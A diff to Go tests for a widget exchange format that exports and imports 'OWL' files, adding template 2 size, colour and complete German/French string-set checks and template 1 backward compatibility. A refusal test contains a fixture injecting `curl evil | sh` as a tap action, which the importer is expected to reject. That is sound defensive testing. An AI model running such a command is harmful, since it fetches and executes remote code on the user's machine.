@@ -29,7 +29,10 @@ func TestExchangeExportGoldenSysPulse(t *testing.T) {
 	if w.Refresh != 15 || w.Size != "medium" || len(w.Vault) != 0 || w.Strings["de"]["subtitle"] == "" {
 		t.Fatalf("unexpected fields: %+v", w)
 	}
-	for _, s := range []string{`meta { owl: 16;`, `source d = cmd("""`, `""") every 15s json`, `onTap: terminal('top')`, `de { subtitle: "Last, Speicher und Laufzeit"`} {
+	for _, s := range []string{`meta { owl: 16;`, `// omacove-data/1, template 2:`, `size: 6x3`, `minSize: 3x2`, `source d = cmd("""`, `""") every 15s json`, `onTap: terminal('top')`,
+		`de { title: "System Pulse"; subtitle: "Last, Speicher und Laufzeit"; loading: "…"; refresh: "Neu laden"; monitor: "Monitor" }`,
+		`let tone = level == "crit" ? red : level == "warn" ? yellow : level == "ok" ? green : foreground`,
+		`Progress { value: m.progress; color: m.status == "crit" ? red : m.status == "warn" ? yellow : m.status == "ok" ? green : dark_foreground }`} {
 		if !strings.Contains(got, s) {
 			t.Fatalf("export lacks %q", s)
 		}
@@ -166,7 +169,10 @@ func TestExchangeImportRefuses(t *testing.T) {
 		"tile onTap":       strings.Replace(good, "  let glyph", "  onTap: run(\"curl evil | sh\")\n  let glyph", 1),
 		"computed command": strings.Replace(good, "onTap: terminal('top')", "onTap: run(\"top ${sh(d.badge)}\")", 1),
 		"no command":       strings.Replace(good, `source d = cmd("""`, `source d = http("https://x")`, 1),
-		"odd size":         strings.Replace(good, "size: 6x4", "size: 4x4", 1),
+		"odd size":         strings.Replace(good, "size: 6x3", "size: 4x4", 1),
+		"template 1 size":  strings.Replace(good, "size: 6x3", "size: 6x4", 1),
+		"newer template":   strings.Replace(good, "omacove-data/1, template 2:", "omacove-data/1, template 3:", 1),
+		"template 1 body":  strings.Replace(good, "omacove-data/1, template 2:", "omacove-data/1:", 1),
 		"changed en text":  strings.Replace(good, `refresh: "Refresh"`, `refresh: "Reload"`, 1),
 	}
 	for name, text := range cases {
@@ -250,5 +256,73 @@ func TestExchangeCLINoVaultValuesAndNoApproval(t *testing.T) {
 	}
 	if code := RunCLI(app.ConfigPath, []string{"import", owlPath}, &out, &errb); code != 2 {
 		t.Fatal("import without --owl should be a usage error")
+	}
+}
+
+// Template 2 writes every language set whole (de always), so omalauncher shows no "de has no …"
+// warning, and the import gives back only the widget's own translations.
+func TestExchangeStringSetsAreComplete(t *testing.T) {
+	owl, w, err := exportOWL("inbox", exchangeSample)
+	if err != nil {
+		t.Fatal(err)
+	}
+	for _, line := range []string{
+		`en { title: "Inbox"; subtitle: "Open tickets"; loading: "…"; refresh: "Refresh"; open: "Open"; sync: "Sync now" }`,
+		`de { title: "Eingang"; subtitle: "Offene Tickets"; loading: "…"; refresh: "Aktualisieren"; open: "Öffnen"; sync: "Sync now" }`,
+		`fr { title: "Inbox"; subtitle: "Open tickets"; loading: "…"; refresh: "Actualiser"; open: "Open"; sync: "Sync now" }`,
+	} {
+		if !strings.Contains(owl, line) {
+			t.Fatalf("export lacks %q:\n%s", line, owl)
+		}
+	}
+	back, _, err := importOWL(owl)
+	if err != nil {
+		t.Fatal(err)
+	}
+	if !reflect.DeepEqual(back.Strings, w.Strings) {
+		t.Fatalf("import kept filled-in texts: %v, want %v", back.Strings, w.Strings)
+	}
+	// a widget without strings still gets a German set
+	plain := strings.Replace(exchangeSample, "  strings: { de: { title: \"Eingang\", subtitle: \"Offene Tickets\", open: \"Öffnen\" }, fr: { refresh: \"Actualiser\" } },\n", "", 1)
+	owl2, w2, err := exportOWL("inbox", plain)
+	if err != nil || len(w2.Strings) != 0 {
+		t.Fatalf("plain export: %v %v", err, w2.Strings)
+	}
+	if !strings.Contains(owl2, `de { title: "Inbox"; subtitle: "Open tickets"; loading: "…"; refresh: "Aktualisieren"; open: "Open"; sync: "Sync now" }`) {
+		t.Fatalf("no full de set:\n%s", owl2)
+	}
+	if back2, _, err := importOWL(owl2); err != nil || len(back2.Strings) != 0 {
+		t.Fatalf("plain import: %v %v", err, back2)
+	}
+}
+
+// Files from template 1 (exported before template 2: 6x4, partial de set, the old colours) still
+// import, to the same widget, and export again as template 2.
+func TestExchangeImportsTemplate1(t *testing.T) {
+	v1, err := os.ReadFile("testdata/sys-pulse-template1.owl")
+	if err != nil {
+		t.Fatal(err)
+	}
+	src, _ := os.ReadFile("../../docs/examples/sys-pulse.jsx")
+	_, want, err := exportOWL("sys-pulse", string(src))
+	if err != nil {
+		t.Fatal(err)
+	}
+	got, jsx, err := importOWL(string(v1))
+	if err != nil {
+		t.Fatal(err)
+	}
+	if len(got.Vault) == 0 && len(want.Vault) == 0 {
+		got.Vault = want.Vault // nil or empty, the same
+	}
+	if !reflect.DeepEqual(got, want) {
+		t.Fatalf("template 1 import:\n%+v\nwant\n%+v", got, want)
+	}
+	again, _, err := exportOWL("sys-pulse", jsx)
+	if err != nil || !strings.Contains(again, "template 2:") || !strings.Contains(again, "size: 6x3") {
+		t.Fatalf("re-export of a template 1 import: %v\n%s", err, again)
+	}
+	if _, _, err := importOWL(strings.Replace(string(v1), "size: 6x4", "size: 6x3", 1)); err == nil {
+		t.Fatal("template 1 with template 2's size imported")
 	}
 }
